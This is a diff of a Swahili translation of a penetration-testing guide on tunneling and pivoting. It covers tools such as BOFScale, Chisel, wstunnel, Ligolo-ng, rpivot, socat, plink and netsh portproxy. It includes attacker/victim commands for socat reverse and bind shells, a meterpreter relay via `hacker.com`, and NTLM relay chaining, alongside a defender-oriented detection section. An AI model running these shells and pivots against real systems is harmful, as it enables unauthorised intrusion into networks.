+CDN na proksi ya chanzo lazima zihifadhi uboreshaji wa WebSocket kwa `/ts2021` na `/derp`, zisambaze `/key` kama HTTP ya kawaida, na zizime muda wa kuisha wa ndani wa kusoma/kuandika kwa sababu vipindi vya relay vinaweza kubaki wazi bila kikomo. Usanidi wa Headscale uliotolewa huwasha `verify_clients`, huchapisha ramani ya DERP iliyopachikwa ya mwendeshaji pekee, na huacha `derp.urls` tupu ili kuzuia kurudi kwenye relay zinazoendeshwa na Tailscale.<sup>[[53]](#references)[[54]](#references)</sup>
 
-### Daemon ya ndani ya mchakato na udhibiti wa named pipe
+### <span class="translation-source-anchor" id="in-process-daemon-and-named-pipe-control"></span>Daemon ya ndani ya mchakato na udhibiti wa bomba lenye jina
 
-Isipokuwa ibadilishwe, entry point ya BOF huanzisha `tailscaled` kwa kutumia `-tun=userspace-networking`, `-state mem:`, na `-no-logs-no-support`, kisha huunda pipe yenye jina la UUID. Huelekeza Go stdout/stderr kupitia OS pipe kwenda kwenye Beacon output API, hivyo daemon kamili na Go runtime hubaki kwenye memory, lakini state na logs haziandikwi kwenye directory ya Tailscale.<sup>[[53]](#references)[[54]](#references)</sup>
+Isipobatilishwa, sehemu ya kuingilia ya BOF huanzisha `tailscaled` kwa kutumia `-tun=userspace-networking`, `-state mem:`, na `-no-logs-no-support`, kisha huunda bomba lenye jina la UUID. Huelekeza stdout/stderr ya Go kupitia bomba la mfumo wa uendeshaji hadi API ya matokeo ya Beacon, kwa hiyo daemon kamili na mazingira ya Go hubaki yakiendeshwa, lakini hali na kumbukumbu hazihifadhiwi kwenye saraka ya Tailscale.<sup>[[53]](#references)[[54]](#references)</sup>
 
-Client nyepesi huiga local API ya Tailscale ya HTTP/1.0 kupitia pipe hiyo. Hufungua pipe kwa `SECURITY_SQOS_PRESENT | SECURITY_IMPERSONATION` kwa sababu safu ya `safesocket` ya daemon hujifanya kuwa client wa pipe, hutuma `Tailscale-Cap: 125`, na huunganisha local API na shughuli za `up`, `down`, `status`, utangazaji wa route, na kuzima.<sup>[[53]](#references)[[54]](#references)</sup>
+Mteja mwepesi huiga API ya ndani ya Tailscale ya HTTP/1.0 kupitia bomba hilo. Hufungua bomba kwa kutumia `SECURITY_SQOS_PRESENT | SECURITY_IMPERSONATION` kwa sababu safu ya `safesocket` ya daemon huiga mteja wa bomba, hutuma `Tailscale-Cap: 125`, na kuelekeza API ya ndani kwenye `up`, `down`, `status`, utangazaji wa njia, na shughuli za kuzima.<sup>[[53]](#references)[[54]](#references)</sup>
 
 > [!WARNING]
-> Usiondoe Go BOF-PE iliyopakiwa kwa mikono baada ya kuiomba daemon izime: goroutines za runtime na garbage collector zinaweza kuendelea kutekelezwa kutoka kwenye memory ambayo loader inaondoa ramani yake. Endesha `tailscaled` katika mchakato wa kutupwa na usimamishe mchakato huo kwa usafishaji wa mwisho.<sup>[[54]](#references)</sup>
+> Usiondoe BOF-PE ya Go iliyopakiwa kwa mkono baada ya kuiomba daemon izime: goroutine za runtime na garbage collector zinaweza kuendelea kutekeleza msimbo kutoka kwenye kumbukumbu ambayo loader huondoa. Endesha `tailscaled` katika mchakato wa kutupwa, kisha usitishe mchakato huo kwa usafishaji wa mwisho.<sup>[[54]](#references)</sup>
 
-### Pitisha trafiki inayoanzia kwenye host kupitia userspace SOCKS5
+### <span class="translation-source-anchor" id="bridge-host-originated-traffic-through-userspace-socks5"></span>Elekeza trafiki iliyoanzishwa na mwenyeji kupitia SOCKS5 ya userspace
 
-Miunganisho inayoingia ya tailnet na subnet routes zilizotangazwa hufanya kazi ndani ya userspace network stack, lakini michakato ya kawaida kwenye host iliyoathiriwa haina OS route inayoingia kwenye overlay. Kwa hiyo, `socksportfwd` husikiliza kwenye TCP port inayofikiwa upande wa victim, huanzisha mazungumzo ya SOCKS5 `NO AUTH` na listener ya daemon ya `0.0.0.0:1080`, hutuma `CONNECT` kwa destination ya tailnet, na hupeleka data pande zote mbili asynchronously. Target ikiwa ni jina la MagicDNS, hutumia `ATYP_DOMAIN`, hivyo `tailscaled` hutatua jina hilo bila kulifichua kwa Windows resolver.<sup>[[53]](#references)[[54]](#references)</sup>
+Miunganisho inayoingia ya tailnet na njia za subnet zilizotangazwa hufanya kazi ndani ya stack ya mtandao ya userspace, lakini michakato ya kawaida kwenye mwenyeji aliyeathiriwa haina njia ya OS kuingia kwenye overlay. Kwa hiyo, `socksportfwd` husikiliza kwenye mlango wa TCP unaoelekea kwa mwathiriwa, hujadiliana kuhusu `NO AUTH` ya SOCKS5 na kisikilizaji cha daemon cha `0.0.0.0:1080`, hutuma `CONNECT` kwa lengwa la tailnet, na kupeleka data katika pande zote mbili bila kusubiri.< Lengwa likiwa jina la MagicDNS, hutumia `ATYP_DOMAIN`, na hivyo kufanya `tailscaled` itatue jina hilo bila kulifichua kwa kitatuzi cha Windows.<sup>[[53]](#references)[[54]](#references)</sup>
 
-Mtiririko wa chini kabisa wa operator umeonyeshwa hapa chini; node ya operator na implant lazima zitumie binaries zilizorekebishwa kwa sababu Tailscale ya kawaida haiwezi kupita kwenye muundo huu wa CDN.<sup>[[53]](#references)[[54]](#references)</sup>
+Mtiririko wa chini kabisa wa opereta umeonyeshwa hapa chini; nodi ya opereta na implant lazima zitumie jozi za binary zilizorekebishwa kwa sababu Tailscale ya kawaida haiwezi kupitisha muundo huu wa CDN.<sup>[[53]](#references)[[54]](#references)</sup>
 
 ```bash
 HEADSCALE_HOSTNAME=<cdn-hostname> docker compose up
@@ -306,17 +306,17 @@ tailscale --socket '\\.\pipe\<uuid>' set --advertise-routes <victim-cidr>
 socksportfwd --t <operator-magicdns-name> --tp 8888 --p 8888
 ```
 
-Forward ya ndani inaweza kutenganisha listener ya uthibitishaji inayoonekana na zana ya relay: lazimisha mashine ithibitishe utambulisho wake kwenye port iliyofungwa ya host iliyoathiriwa, pitisha trafiki hiyo kupitia tailnet hadi `ntlmrelayx`, kisha ipeleke kwa AD CS, LDAP, HTTP, SMB, au target nyingine inayooana. Tazama [WebDAV NTLM coercion](../windows-hardening/ntlm/places-to-steal-ntlm-creds.md#webdav-auth-coercion--credential-validation-via-davclntdlldavsetcookie) na [ESC8 relay to AD CS](../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8) kwa hatua mahususi za udhaifu; BOFScale ni ya usafirishaji tu.<sup>[[54]](#references)</sup>
+Usambazaji wa ndani unaweza kutenganisha kisikilizaji kinachoonekana cha uthibitishaji na zana ya relay: shurutisha mashine ithibitishe utambulisho kwenye mlango uliofungwa wa mwenyeji aliyeathiriwa, kisha usambaze muunganisho huo kupitia tailnet hadi `ntlmrelayx`, na upeleke relay kuendelea hadi AD CS, LDAP, HTTP, SMB, au lengwa jingine linalooana. Angalia [Kulazimisha uthibitishaji wa WebDAV NTLM](../windows-hardening/ntlm/places-to-steal-ntlm-creds.md#webdav-auth-coercion--credential-validation-via-davclntdlldavsetcookie) na [Relay ya ESC8 hadi AD CS](../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8) kwa hatua mahususi za kila udhaifu; BOFScale ni njia ya usafirishaji pekee.<sup>[[54]](#references)</sup>
 
-### Utambuzi
+### <span class="translation-source-anchor" id="detection"></span>Ugunduzi
 
-Tafuta mchanganyiko wa viashiria badala ya kutegemea kiashiria kimoja dhaifu: runtime ya Go katika mchakato ambao kwa kawaida hautumii Go, pipe ya UUID yenye SDDL ruhusu `D:(A;;GA;;;WD)`, listener ya SOCKS isiyotarajiwa kwenye `0.0.0.0:1080`, na WebSocket za TLS zinazodumu kwa muda mrefu hadi kwenye anwani za CDN. Ukaguzi wa TLS ukiwa umewashwa, weka alama kwenye `Sec-WebSocket-Protocol: derp` au `ts2021` ikiwa mchakato unaomiliki si huduma ya `tailscaled` iliyoidhinishwa. Kanuni za `bofscale.yar` za repository zina saini za kumbukumbu za vipengele vyote vitatu vya BOF-PE.<sup>[[53]](#references)[[54]](#references)</sup>
+Tafuta mchanganyiko wa viashiria badala ya kiashiria kimoja dhaifu: runtime ya Go ndani ya mchakato ambao kwa kawaida hautumii Go, bomba la UUID lenye SDDL ruhusu `D:(A;;GA;;;WD)`, kisikilizaji cha SOCKS kisichotarajiwa kwenye `0.0.0.0:1080`, na WebSocket za TLS zinazodumu kwa muda mrefu kuelekea anwani za CDN. Ukaguzi wa TLS ukiwa umewashwa, tia alama kwa `Sec-WebSocket-Protocol: derp` au `ts2021` wakati mchakato unaomiliki si huduma ya `tailscaled` iliyoidhinishwa. Sheria za `bofscale.yar` za hifadhi hii ya msimbo hutoa saini za kumbukumbu kwa vipengele vyote vitatu vya BOF-PE.<sup>[[53]](#references)[[54]](#references)</sup>
 
 ## reGeorg
 
 [https://github.com/sensepost/reGeorg](https://github.com/sensepost/reGeorg)
 
-Mradi huu hutoa endpoints za web tunnel kama vile `tunnel.aspx`, `tunnel.ashx`, `tunnel.jsp`, na `tunnel.php`; pakia endpoint moja inayotumika kabla ya kuanzisha proxy ya ndani.<sup>[[15]](#references)</sup>
+Mradi huu hutoa vituo vya mwisho vya handaki za wavuti kama vile `tunnel.aspx`, `tunnel.ashx`, `tunnel.jsp`, na `tunnel.php`; pakia kituo kimoja cha mwisho kinachotumika kabla ya kuanzisha proksi ya ndani.<sup>[[15]](#references)</sup>
 
 ```bash
 python reGeorgSocksProxy.py -p 8080 -u http://upload.sensepost.net:8080/tunnel/tunnel.jsp
@@ -324,10 +324,10 @@ python reGeorgSocksProxy.py -p 8080 -u http://upload.sensepost.net:8080/tunnel/t
 
 ## Chisel
 
-Unaweza kuipakua kutoka kwenye ukurasa wa matoleo wa [https://github.com/jpillora/chisel](https://github.com/jpillora/chisel)\
-Chisel hupitisha trafiki ya TCP/UDP kupitia HTTP kwa kutumia muunganisho unaolindwa na SSH; tumia matoleo yanayooana ya client/server na uhakikishe sintaksia ya amri ya toleo ulilochagua.<sup>[[16]](#references)</sup>
+Unaweza kuipakua kutoka ukurasa wa matoleo wa [https://github.com/jpillora/chisel](https://github.com/jpillora/chisel)\
+Chisel husafirisha trafiki ya TCP/UDP kupitia HTTP kwa kutumia muunganisho unaolindwa na SSH; tumia miundo ya mteja/seva inayoendana na uthibitishe sintaksia ya amri ya toleo lililochaguliwa.<sup>[[16]](#references)</sup>
 
-### socks
+### <span class="translation-source-anchor" id="socks-1"></span>sokis
 
 ```bash
 ./chisel server -p 8080 --reverse #Server -- Attacker
@@ -338,7 +338,7 @@ Chisel hupitisha trafiki ya TCP/UDP kupitia HTTP kwa kutumia muunganisho unaolin
 ./chisel client -v 10.10.10.10:8080 socks #Attacker
 ```
 
-### Port forwarding
+### <span class="translation-source-anchor" id="port-forwarding"></span>Usambazaji wa mlango
 
 ```bash
 ./chisel_1.7.6_linux_amd64 server -p 12312 --reverse #Server -- Attacker
@@ -347,11 +347,11 @@ Chisel hupitisha trafiki ya TCP/UDP kupitia HTTP kwa kutumia muunganisho unaolin
 
 ## wstunnel
 
-[`wstunnel`](https://github.com/erebe/wstunnel) hupitisha forward za static au dynamic kupitia WebSocket, HTTP/2, au WebTransport (HTTP/3 juu ya QUIC). Builds za sasa zinaunga mkono TCP, UDP, Unix sockets, stdio, SOCKS5, HTTP proxying, na listeners za Linux transparent-proxy katika modes za forward na reverse.<sup>[[52]](#references)</sup>
+[`wstunnel`](https://github.com/erebe/wstunnel) husafirisha usambazaji tuli au wa nguvu kupitia WebSocket, HTTP/2, au WebTransport (HTTP/3 kupitia QUIC). Miundo ya sasa inasaidia TCP, UDP, soketi za Unix, stdio, SOCKS5, upitishaji kupitia proksi ya HTTP, na visikilizaji vya proksi-wazi vya Linux katika hali za kuelekeza na kurudi nyuma.<sup>[[52]](#references)</sup>
 
-### Reverse SOCKS5 pivot
+### <span class="translation-source-anchor" id="reverse-socks5-pivot"></span>Uelekezaji wa SOCKS5 wa kurudi nyuma
 
-Endesha server kwenye attacker na ufanye pivot iunganishe kwa njia ya outbound kwa kutumia `-R`. Katika mwelekeo huu, listener ya SOCKS5 huundwa kwenye **server**, huku connections zinazoombwa zikianzia kwenye mtandao wa **client/pivot**.<sup>[[52]](#references)</sup>
+Endesha seva kwenye mashine ya mshambuliaji na ufanye uelekezaji uanzishe muunganisho wa nje kwa kutumia `-R`. Katika mwelekeo huu, kisikilizaji cha SOCKS5 huundwa kwenye **seva** , huku miunganisho iliyoombwa ikitoka kwenye mtandao wa **mteja/uelekezaji** .<sup>[[52]](#references)</sup>
 
 ```bash
 # Attacker: use a certificate valid for pivot.example
@@ -365,29 +365,29 @@ wstunnel client --tls-verify-certificate \
 proxychains nmap -n -Pn -sT -p 445,3389 10.10.10.0/24
 ```
 
-Reverse static forward hutumia mwelekeo uleule. Kwa mfano, ifuatayo huweka `10.10.10.20:445`, kama inavyofikiwa kupitia pivot, kwenye loopback port `8445` ya mshambuliaji:<sup>[[52]](#references)</sup>
+Uelekezaji tuli wa kurudi nyuma hutumia mwelekeo huohuo. Kwa mfano, amri ifuatayo hufichua `10.10.10.20:445`, kama inavyofikiwa na uelekezaji, kwenye porti ya loopback ya mshambuliaji `8445`:<sup>[[52]](#references)</sup>
 
 ```bash
 wstunnel client --tls-verify-certificate \
   -R 'tcp://127.0.0.1:8445:10.10.10.20:445' wss://pivot.example:443
 ```
 
-### Maelezo ya Egress na transport
+### <span class="translation-source-anchor" id="egress-and-transport-details"></span>Maelezo ya trafiki ya kutoka na usafirishaji
 
-- Ongeza `-p http://user:pass@proxy:8080` kwa client ili kupita kwenye HTTP proxy iliyo wazi. Tumia `socks5h://127.0.0.1:1080` katika clients kama `curl` (au wezesha proxied DNS kwenye application) ili majina ya ndani yatatuliwe upande wa pili wa tunnel badala ya kuvuja kwa resolver ya ndani.<sup>[[52]](#references)</sup>
-- `wss://` huchagua WebSocket iliyolindwa kwa TLS. Client ya `https://` huchagua HTTP/2, lakini buffering au ubadilishaji wa HTTP/1 unaofanywa na reverse proxies/CDNs mara nyingi huvuruga stream ya pande mbili; wakati wa kujaribu hali hii, onyesha server ya wstunnel moja kwa moja.<sup>[[52]](#references)</sup>
-- `wts://` huchagua WebTransport kupitia QUIC. Anzisha server kwa `--enable-webtransport` (au URL ya kusikiliza ya `wts://`) na uruhusu UDP kwenye port ya kusikiliza. Hali hii haiwezi kupita kwenye HTTP `CONNECT` proxy ya kawaida kwa sababu proxy hiyo husafirisha TCP.<sup>[[52]](#references)</sup>
+- Ongeza `-p http://user:pass@proxy:8080` kwenye mteja ili kupitia proksi ya HTTP iliyoainishwa. Tumia `socks5h://127.0.0.1:1080` katika wateja kama vile `curl` (au washa DNS inayopitia proksi kwenye programu) ili majina ya ndani yatatuliwe upande wa pili wa handaki badala ya kuvuja kwa kitatuzi cha ndani.<sup>[[52]](#references)</sup>
+- `wss://` huchagua WebSocket iliyolindwa kwa TLS. Mteja wa `https://` huchagua HTTP/2, lakini uwekaji akiba au ubadilishaji wa HTTP/1 unaofanywa na proksi za nyuma/CDN mara nyingi huvunja mtiririko wa njia mbili; wakati wa kujaribu hali hii, fanya seva ya wstunnel ipatikane moja kwa moja.<sup>[[52]](#references)</sup>
+- `wts://` huchagua WebTransport kupitia QUIC. Anzisha seva kwa `--enable-webtransport` (au URL ya kusikiliza ya `wts://`) na uruhusu UDP kwenye porti ya kusikilizia. Hali hii haiwezi kupita kwenye proksi ya kawaida ya HTTP `CONNECT`, kwa sababu proksi hiyo husafirisha TCP.<sup>[[52]](#references)</sup>
 
 > [!WARNING]
-> Mradi wa upstream unaonya usichukulie certificate yake ya kujisaini iliyopachikwa kuwa kinga ya faragha. Pendelea certificate maalum iliyo halali pamoja na `--tls-verify-certificate` (au mTLS), weka proxy listeners kwenye loopback isipokuwa ufikiaji wa mbali unakusudiwa, na tumia tunnel kwa protocols ambazo tayari ni salama wakati usiri ni muhimu.<sup>[[52]](#references)</sup>
+> Mradi wa upstream unaonya dhidi ya kuchukulia cheti chake kilichopachikwa, kilichojisaini chenyewe, kama kinga ya faragha. Pendelea cheti maalum halali pamoja na `--tls-verify-certificate` (au mTLS), weka visikilizaji vya proksi kwenye loopback isipokuwa ufikiaji wa mbali unakusudiwe, na pitisha itifaki ambazo tayari ni salama kwenye handaki pale usiri unapohitajika.<sup>[[52]](#references)</sup>
 
 ## Ligolo-ng
 
 [https://github.com/nicocha30/ligolo-ng](https://github.com/nicocha30/ligolo-ng)
 
-Mwongozo wa kuanza haraka wa Ligolo-ng unaeleza interface ya TUN kwenye proxy, uthibitishaji wa alama ya vidole ya certificate kwa agent, na usanidi wa route kwa mtandao unaopitishwa kwenye tunnel.<sup>[[17]](#references)</sup>
+Mwongozo wa kuanza haraka wa Ligolo-ng unaeleza kiolesura cha TUN kwenye proksi, uthibitishaji wa alama ya kidole ya cheti kwa wakala, na usanidi wa njia za mtandao unaopitishwa kwenye handaki.<sup>[[17]](#references)</sup>
 
-### Tunneling
+### <span class="translation-source-anchor" id="tunneling"></span>Kuweka handaki
 
 ```bash
 # Start proxy server and automatically generate self-signed TLS certificates -- Attacker
@@ -411,9 +411,9 @@ interface_add_route --name "ligolo" --route <network_address_agent>/<netmask_age
 interface_list
 ```
 
-### Kufunga Agent na Kusikiliza
+### <span class="translation-source-anchor" id="agent-binding-and-listening"></span>Kuunganisha na kusikiliza kwa wakala
 
-Ligolo-ng inaweza kuongeza wasikilizaji kwenye agent wanaosambaza trafiki kwa anwani ya upande wa proxy, na masafa yake yaliyohifadhiwa ya `240.0.0.0/4` yanaweza kuelekezwa ili kufikia huduma za ndani za agent.<sup>[[18]](#references)[[19]](#references)</sup>
+Ligolo-ng inaweza kuongeza visikilizaji kwenye wakala vinavyoelekeza kwenye anwani ya upande wa proksi, na masafa yake yaliyohifadhiwa ya `240.0.0.0/4` yanaweza kuelekezwa ili kufikia huduma za ndani za wakala.<sup>[[18]](#references)[[19]](#references)</sup>
 
 ```bash
 # Establish a tunnel from the proxy server to the agent
@@ -423,7 +423,7 @@ listener_add --addr 0.0.0.0:30000 --to 127.0.0.1:10000 --tcp
 listener_list
 ```
 
-### Kufikia Bandari za Ndani za Agent
+### <span class="translation-source-anchor" id="access-agents-local-ports"></span>Kufikia porti za ndani za wakala
 
 ```bash
 # Establish a tunnel from the proxy server to the agent
@@ -435,7 +435,7 @@ interface_add_route --name "ligolo" --route 240.0.0.1/32
 
 [https://github.com/klsecservices/rpivot](https://github.com/klsecservices/rpivot)
 
-Rpivot huanzisha reverse tunnel kutoka kwa mwathiriwa na kufichua SOCKS4 proxy kwenye anwani ya loopback ya mshambuliaji; README yake pia inaeleza credentials za NTLM-proxy na chaguo za hash.<sup>[[20]](#references)</sup>
+Rpivot huanzisha handaki la kurudi nyuma kutoka kwa mwathiriwa na kufichua proksi ya SOCKS4 kwenye anwani ya loopback ya mshambuliaji; README yake pia inaeleza vitambulisho vya proksi ya NTLM na chaguo za heshi.<sup>[[20]](#references)</sup>
 
 ```bash
 attacker> python server.py --server-port 9999 --server-ip 0.0.0.0 --proxy-ip 127.0.0.1 --proxy-port 1080
@@ -445,7 +445,7 @@ attacker> python server.py --server-port 9999 --server-ip 0.0.0.0 --proxy-ip 127
 victim> python client.py --server-ip <rpivot_server_ip> --server-port 9999
 ```
 
-Pivot kupitia **NTLM proxy**
+Kupitia **proksi ya NTLM**
 
 ```bash
 victim> python client.py --server-ip <rpivot_server_ip> --server-port 9999 --ntlm-proxy-ip <proxy_ip> --ntlm-proxy-port 8080 --domain CONTOSO.COM --username Alice --password P@ssw0rd
@@ -459,35 +459,35 @@ victim> python client.py --server-ip <rpivot_server_ip> --server-port 9999 --ntl
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-Socat huunganisha aina za anwani kama `TCP-LISTEN`, `EXEC`, `SOCKS4A`, `OPENSSL`, na `PROXY`; mifano iliyo hapa chini inachanganya endpoints hizo zilizoandikwa kwenye nyaraka.<sup>[[21]](#references)</sup>
+Socat huunganisha aina za anwani kama vile `TCP-LISTEN`, `EXEC`, `SOCKS4A`, `OPENSSL`, na `PROXY`; mifano iliyo hapa chini inaunganisha ncha hizo zilizoandikwa kwenye nyaraka.<sup>[[21]](#references)</sup>
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>Shell ya kusikiliza
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP4:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>Shell ya kurejesha muunganisho
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
 victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 ```
 
-### Port2Port
+### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port
 
 ```bash
 socat TCP4-LISTEN:<lport>,fork TCP4:<redirect_ip>:<rport> &
 ```
 
-### Port2Port kupitia SOCKS
+### <span class="translation-source-anchor" id="port2port-through-socks"></span>Port2Port kupitia socks
 
 ```bash
 socat TCP4-LISTEN:1234,fork SOCKS4A:127.0.0.1:google.com:80,socksport=5678
 ```
 
-### Meterpreter kupitia SSL Socat
+### <span class="translation-source-anchor" id="meterpreter-through-ssl-socat"></span>Meterpreter kupitia SSL Socat
 
 ```bash
 #Create meterpreter backdoor to port 3333 and start msfconsole listener in that port
@@ -499,7 +499,7 @@ victim> socat.exe TCP-LISTEN:2222 OPENSSL,verify=1,cert=client.pem,cafile=server
 #Execute the meterpreter
 ```
 
-Unaweza kuelekeza muunganisho kupitia **proxy isiyohitaji uthibitishaji** kwa kutumia aina ya anwani `PROXY` iliyoelezwa kwenye nyaraka za socat, kwa kutekeleza mstari huu badala ya ule wa mwisho kwenye console ya mwathiriwa.<sup>[[21]](#references)</sup>
+Unaweza kupitisha **proksi isiyohitaji uthibitishaji** kwa kutumia aina ya anwani ya `PROXY` iliyoandikwa kwenye nyaraka za socat kwa kutekeleza mstari huu badala ya mstari uliotangulia kwenye dashibodi ya mwathiriwa.<sup>[[21]](#references)</sup>
 
 ```bash
 OPENSSL,verify=1,cert=client.pem,cafile=server.crt,connect-timeout=5|PROXY:hacker.com:443,connect-timeout=5|TCP:proxy.lan:8080,connect-timeout=5
@@ -507,11 +507,11 @@ OPENSSL,verify=1,cert=client.pem,cafile=server.crt,connect-timeout=5|PROXY:hacke
 
 [https://funoverip.net/2011/01/reverse-ssl-backdoor-with-socat-and-metasploit/](https://funoverip.net/2011/01/reverse-ssl-backdoor-with-socat-and-metasploit/)
 
-### SSL Socat Tunnel
+### <span class="translation-source-anchor" id="ssl-socat-tunnel"></span>Mfereji wa SSL Socat
 
-**/bin/sh console**
+**Dashibodi ya /bin/sh**
 
-Tengeneza vyeti pande zote mbili: Client na Server
+Unda vyeti pande zote mbili: Mteja na Seva
 
 ```bash
 # Execute these commands on both sides
@@ -527,9 +527,9 @@ attacker-listener> socat OPENSSL-LISTEN:433,reuseaddr,cert=server.pem,cafile=cli
 victim> socat STDIO OPENSSL-CONNECT:localhost:433,cert=client.pem,cafile=server.crt
 ```
 
-### Remote Port2Port
+### <span class="translation-source-anchor" id="remote-port2port-1"></span>Port2Port ya mbali
 
-Unganisha porti ya ndani ya SSH (22) na porti 443 kwenye host ya mshambuliaji.
+Unganisha mlango wa SSH wa ndani (22) na mlango wa 443 wa seva pangishi ya mshambuliaji
 
 ```bash
 attacker> sudo socat TCP4-LISTEN:443,reuseaddr,fork TCP4-LISTEN:2222,reuseaddr #Redirect port 2222 to port 443 in localhost
@@ -539,22 +539,22 @@ attacker> ssh localhost -p 2222 -l www-data -i vulnerable #Connects to the ssh o
 
 ## Plink.exe
 
-Plink ni zana ya PuTTY ya kuunganisha kupitia mstari wa amri, yenye chaguo za SSH forwarding zinazofanana na `ssh`.<sup>[[22]](#references)</sup>
+Plink ni zana ya PuTTY ya kuunganisha kupitia mstari wa amri, yenye chaguo za usambazaji wa SSH zinazofanana na `ssh`.<sup>[[22]](#references)</sup>
 
-Tumia herufi kubwa `-P` kwa port ya SSH. `-pw` imehifadhiwa kwa ajili ya uoanifu, lakini hufichua nenosiri kwenye orodha ya michakato; inapowezekana, pendelea uthibitishaji kwa key au `-pwfile`.<sup>[[22]](#references)[[23]](#references)</sup>
+Tumia herufi kubwa `-P` kwa mlango wa SSH. `-pw` imehifadhiwa kwa ajili ya uoanifu, lakini huonyesha nenosiri kwenye orodha ya michakato; inapowezekana, pendelea uthibitishaji kwa ufunguo au `-pwfile`.<sup>[[22]](#references)[[23]](#references)</sup>
 
-Kwa kuwa binary hii itatekelezwa kwenye mashine ya mwathiriwa na ni SSH client, fungua huduma na port ya SSH kwa ajili ya reverse connection; mfano ufuatao unatumia `-R` ku-forward port inayoweza kufikiwa ndani ya nchi hadi kwenye mashine ya mshambuliaji.<sup>[[22]](#references)</sup>
+Kwa kuwa programu hii ya jozi itatekelezwa kwenye kompyuta ya mwathiriwa na ni mteja wa SSH, fungua huduma ya SSH na mlango kwa muunganisho wa kurudi nyuma; mfano ufuatao unatumia `-R` kusambaza mlango unaofikika ndani hadi kwenye mashine ya mshambuliaji.<sup>[[22]](#references)</sup>
 
 ```bash
 echo y | plink.exe -l <Our_valid_username> -pw <valid_password> [-P <port>] -R <port_ in_our_host>:<next_ip>:<final_port> <your_ip>
 echo y | plink.exe -l root -pw password [-P 2222] -R 9090:127.0.0.1:9090 10.11.0.41 #Local port 9090 to out port 9090
 ```
 
-## Windows netsh
+## <span class="translation-source-anchor" id="windows-netsh"></span>netsh ya Windows
 
-### Port2Port
+### <span class="translation-source-anchor" id="port2port-3"></span>Port2Port
 
-Tumia muktadha wenye ruhusa zinazohitajika na host unapounda au kubadilisha sheria za `portproxy` zinazoendelea kuwepo. Microsoft inaandika kuhusu miundo ya kuongeza, kuonyesha na kufuta `v4tov4` inayotumika hapa chini.<sup>[[24]](#references)</sup>
+Tumia muktadha wenye ruhusa zinazohitajika na seva pangishi unapounda au kubadilisha sheria endelevu za `portproxy`. Microsoft inaandika nyaraka za miundo ya kuongeza, kuonyesha na kufuta `v4tov4` inayotumika hapa chini.<sup>[[24]](#references)</sup>
 
 ```bash
 netsh interface portproxy add v4tov4 listenaddress= listenport= connectaddress= connectport= protocol=tcp
@@ -566,63 +566,63 @@ netsh interface portproxy show v4tov4
 netsh interface portproxy delete v4tov4 listenaddress=0.0.0.0 listenport=4444
 ```
 
-### Kusambaza `portproxy` kupitia kazi iliyoratibiwa
+### <span class="translation-source-anchor" id="deploying-portproxy-through-a-scheduled-task"></span>Kusambaza `portproxy` kupitia kazi iliyoratibiwa
 
-Wakati credentials za msimamizi zinapatikana, utekelezaji wa Task Scheduler wa mbali unaweza kusakinisha kanuni asilia ya forwarding bila kupakia relay maalum. Kwa mfano, [Impacket `atexec`](../windows-hardening/lateral-movement/atexec.md) inaweza kufanya pivot isikilize kwenye TCP/443 na kuelekeza muunganisho kwenye huduma ya ndani ya SMB.<sup>[[57]](#references)[[58]](#references)</sup>
+Vitambulisho vya msimamizi vinapopatikana, utekelezaji wa mbali wa Kipanga Kazi unaweza kusakinisha sheria asilia ya usambazaji bila kupakia kifaa maalumu cha relay. Kwa mfano, [Impacket `atexec`](../windows-hardening/lateral-movement/atexec.md) inaweza kusanidi sehemu ya kupitishia trafiki isikilize kwenye TCP/443 na kuelekeza muunganisho kwenye huduma ya ndani ya SMB.<sup>[[57]](#references)[[58]](#references)</sup>
 
 ```bash
 atexec.py 'DOMAIN/USER:PASSWORD'@<PIVOT> \
   'netsh interface portproxy add v4tov4 listenport=443 connectaddress=10.0.12.101 connectport=445'
 ```
 
-Kanuni hii ni ya kudumu, kwa hivyo iorodheshe kwa kutumia `netsh interface portproxy show v4tov4` na uiondoe waziwazi baada ya majaribio. Kumbuka kwamba `portproxy` hutoa forwarding pekee; firewall ya host lazima pia iruhusu port inayosikilizwa.<sup>[[24]](#references)</sup>
+Sheria hii ni endelevu, kwa hiyo ihesabu kwa kutumia `netsh interface portproxy show v4tov4` na uiondoe mwenyewe baada ya kuijaribu. Kumbuka kwamba `portproxy` husambaza trafiki pekee; ngome ya seva pangishi lazima pia iruhusu mlango wa kusikilizia.<sup>[[24]](#references)</sup>
 
-## SocksOverRDP & Proxifier
+## <span class="translation-source-anchor" id="socksoverrdp--proxifier"></span>SocksOverRDP na Proxifier
 
 Unahitaji kuwa na **ufikiaji wa RDP kwenye mfumo**.\
 Pakua:
 
-SocksOverRDP hutumia Remote Desktop Dynamic Virtual Channels kubeba muunganisho wa SOCKS5 kupitia session iliyopo ya RDP; plugin ya client husikiliza kwenye `127.0.0.1:1080` huku component ya server ikiendeshwa kwenye lengo la RDP.<sup>[[25]](#references)</sup>
+SocksOverRDP hutumia Vituo Pepe Vinavyobadilika vya Eneo-kazi la Mbali kubeba muunganisho wa SOCKS5 kupitia kipindi cha RDP kilichopo; programu-jalizi ya mteja husikiliza kwenye `127.0.0.1:1080`, huku kipengele cha seva kikiendeshwa kwenye lengwa la RDP.<sup>[[25]](#references)</sup>
 
-1. [SocksOverRDP x64 Binaries](https://github.com/nccgroup/SocksOverRDP/releases) - Tool hii hutumia `Dynamic Virtual Channels` (`DVC`) kutoka kwenye kipengele cha Remote Desktop Service cha Windows. DVC inahusika na **kutunnelisha packets kupitia muunganisho wa RDP**.
-2. [Proxifier Portable Binary](https://www.proxifier.com/download/#win-tab)
